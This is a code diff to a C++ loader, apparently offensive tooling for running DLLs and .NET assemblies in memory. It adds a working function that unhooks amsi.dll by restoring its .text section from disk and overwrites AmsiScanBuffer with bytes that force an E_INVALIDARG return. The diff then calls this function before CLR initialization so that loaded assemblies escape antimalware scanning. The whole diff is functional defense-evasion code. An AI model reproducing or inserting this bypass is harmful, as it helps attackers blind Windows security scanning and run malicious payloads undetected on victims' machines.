@@ -983,6 +983,153 @@ bool Loader::cleanup(LPVOID baseAddress, PEHeader& pe, std::vector<BYTE>& rawDll
     return true;
 }
 
+bool Loader::patchAmsi()
+{
+    // Step 1: Load amsi.dll into the process
+    HMODULE hAmsi = (HMODULE)pLoadLibraryA("amsi.dll");
+    if (!hAmsi) {
+        std::cerr << "[!] Failed to load amsi.dll" << std::endl;
+        return false;
+    }
+    std::cout << "[*] amsi.dll loaded at: 0x" << std::hex << (UINT_PTR)hAmsi << std::dec << std::endl;
+
+    // Step 2: Resolve file I/O APIs on-the-fly from kernel32
+    typedef HANDLE(WINAPI* fnCreateFileA)(LPCSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
+    typedef BOOL(WINAPI* fnReadFile)(HANDLE, LPVOID, DWORD, LPDWORD, LPOVERLAPPED);
+    typedef DWORD(WINAPI* fnGetFileSize)(HANDLE, LPDWORD);
+    typedef BOOL(WINAPI* fnCloseHandle)(HANDLE);
+    typedef BOOL(WINAPI* fnVirtualFree)(LPVOID, SIZE_T, DWORD);
+
+    fnCreateFileA pCreateFileA = (fnCreateFileA)pGetProcAddress(hKernel32, "CreateFileA");
+    fnReadFile pReadFile = (fnReadFile)pGetProcAddress(hKernel32, "ReadFile");
+    fnGetFileSize pGetFileSize = (fnGetFileSize)pGetProcAddress(hKernel32, "GetFileSize");
+    fnCloseHandle pCloseHandle = (fnCloseHandle)pGetProcAddress(hKernel32, "CloseHandle");
+    fnVirtualFree pVirtualFree = (fnVirtualFree)pGetProcAddress(hKernel32, "VirtualFree");
+
+    if (!pCreateFileA || !pReadFile || !pGetFileSize || !pCloseHandle || !pVirtualFree) {
+        std::cerr << "[!] Failed to resolve file I/O APIs" << std::endl;
+        return false;
+    }
+
+    // Step 3: Read clean amsi.dll from disk
+    HANDLE hFile = pCreateFileA("C:\\Windows\\System32\\amsi.dll",
+        GENERIC_READ, FILE_SHARE_READ, NULL, OPEN_EXISTING, 0, NULL);
+    if (hFile == INVALID_HANDLE_VALUE) {
+        std::cerr << "[!] Failed to open amsi.dll from disk" << std::endl;
+        return false;
+    }
+
+    DWORD fileSize = pGetFileSize(hFile, NULL);
+    if (fileSize == INVALID_FILE_SIZE || fileSize == 0) {
+        std::cerr << "[!] Failed to get amsi.dll file size" << std::endl;
+        pCloseHandle(hFile);
+        return false;
+    }
+
+    LPVOID diskBuffer = pVirtualAlloc(NULL, fileSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+    if (!diskBuffer) {
+        std::cerr << "[!] Failed to allocate buffer for disk copy" << std::endl;
+        pCloseHandle(hFile);
+        return false;
+    }
+
+    DWORD bytesRead = 0;
+    if (!pReadFile(hFile, diskBuffer, fileSize, &bytesRead, NULL) || bytesRead != fileSize) {
+        std::cerr << "[!] Failed to read amsi.dll from disk" << std::endl;
+        pVirtualFree(diskBuffer, 0, MEM_RELEASE);
+        pCloseHandle(hFile);
+        return false;
+    }
+    pCloseHandle(hFile);
+
+    // Step 4: Find .text section in the on-disk copy
+    PIMAGE_DOS_HEADER diskDos = (PIMAGE_DOS_HEADER)diskBuffer;
+    PIMAGE_NT_HEADERS diskNt = (PIMAGE_NT_HEADERS)((UINT_PTR)diskBuffer + diskDos->e_lfanew);
+    PIMAGE_SECTION_HEADER diskSections = IMAGE_FIRST_SECTION(diskNt);
+
+    PIMAGE_SECTION_HEADER diskText = nullptr;
+    for (WORD i = 0; i < diskNt->FileHeader.NumberOfSections; i++) {
+        if (memcmp(diskSections[i].Name, ".text", 5) == 0) {
+            diskText = &diskSections[i];
+            break;
+        }
+    }
+
+    if (!diskText) {
+        std::cerr << "[!] Could not find .text section in disk copy" << std::endl;
+        pVirtualFree(diskBuffer, 0, MEM_RELEASE);
+        return false;
+    }
+
+    // Step 5: Find .text section in the in-memory copy
+    PIMAGE_DOS_HEADER memDos = (PIMAGE_DOS_HEADER)hAmsi;
+    PIMAGE_NT_HEADERS memNt = (PIMAGE_NT_HEADERS)((UINT_PTR)hAmsi + memDos->e_lfanew);
+    PIMAGE_SECTION_HEADER memSections = IMAGE_FIRST_SECTION(memNt);
+
+    PIMAGE_SECTION_HEADER memText = nullptr;
+    for (WORD i = 0; i < memNt->FileHeader.NumberOfSections; i++) {
+        if (memcmp(memSections[i].Name, ".text", 5) == 0) {
+            memText = &memSections[i];
+            break;
+        }
+    }
+
+    if (!memText) {
+        std::cerr << "[!] Could not find .text section in memory" << std::endl;
+        pVirtualFree(diskBuffer, 0, MEM_RELEASE);
+        return false;
+    }
+
+    // Step 6: Unhook — overwrite in-memory .text with clean disk copy
+    LPVOID memTextAddr = (LPVOID)((UINT_PTR)hAmsi + memText->VirtualAddress);
+    LPVOID diskTextAddr = (LPVOID)((UINT_PTR)diskBuffer + diskText->PointerToRawData);
+    DWORD textSize = memText->Misc.VirtualSize;
+
+    DWORD oldProtect = 0;
+    if (!pVirtualProtect(memTextAddr, textSize, PAGE_EXECUTE_READWRITE, &oldProtect)) {
+        std::cerr << "[!] VirtualProtect failed on .text section" << std::endl;
+        pVirtualFree(diskBuffer, 0, MEM_RELEASE);
+        return false;
+    }
+
+    memcpy(memTextAddr, diskTextAddr, textSize);
+
+    DWORD tmp = 0;
+    pVirtualProtect(memTextAddr, textSize, oldProtect, &tmp);
+    pVirtualFree(diskBuffer, 0, MEM_RELEASE);
+
+    std::cout << "[+] AMSI .text section restored from disk (unhooked)" << std::endl;
+
+    // Step 7: Patch AmsiScanBuffer to return E_INVALIDARG
+    FARPROC pAmsiScanBuffer = pGetProcAddress(hAmsi, "AmsiScanBuffer");
+    if (!pAmsiScanBuffer) {
+        std::cerr << "[!] Failed to resolve AmsiScanBuffer" << std::endl;
+        return false;
+    }
+
+    DWORD oldProt = 0;
+#ifdef _M_X64
+    // x64: mov eax, 0x80070057; ret
+    BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3 };
+#else
+    // x86: mov eax, 0x80070057; ret 0x18 (stdcall, 6 params)
+    BYTE patch[] = { 0xB8, 0x57, 0x00, 0x07, 0x80, 0xC2, 0x18, 0x00 };
+#endif
+
+    if (!pVirtualProtect((LPVOID)pAmsiScanBuffer, sizeof(patch), PAGE_READWRITE, &oldProt)) {
+        std::cerr << "[!] VirtualProtect failed on AmsiScanBuffer" << std::endl;
+        return false;
+    }
+
+    memcpy((LPVOID)pAmsiScanBuffer, patch, sizeof(patch));
+
+    DWORD tmp2 = 0;
+    pVirtualProtect((LPVOID)pAmsiScanBuffer, sizeof(patch), oldProt, &tmp2);
+
+    std::cout << "[+] AmsiScanBuffer patched successfully" << std::endl;
+    return true;
+}
+
 bool Loader::isNetAssembly(const std::vector<BYTE>& rawDll) {
     PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)rawDll.data();
     if (dos->e_magic != IMAGE_DOS_SIGNATURE)
@@ -998,6 +1145,11 @@ bool Loader::isNetAssembly(const std::vector<BYTE>& rawDll) {
 
 bool Loader::executeNetAssembly(const std::vector<BYTE>& assemblyBytes, const std::vector<std::string>& args)
 {
+    // Patch AMSI before CLR initialization
+    if (!patchAmsi()) {
+        std::cerr << "[!] AMSI patch failed, continuing anyway..." << std::endl;
+    }
+
     ICLRMetaHost* pMetaHost = NULL;
     ICLRRuntimeInfo* pRuntime = NULL;
     ICorRuntimeHost* pCorHost = NULL;
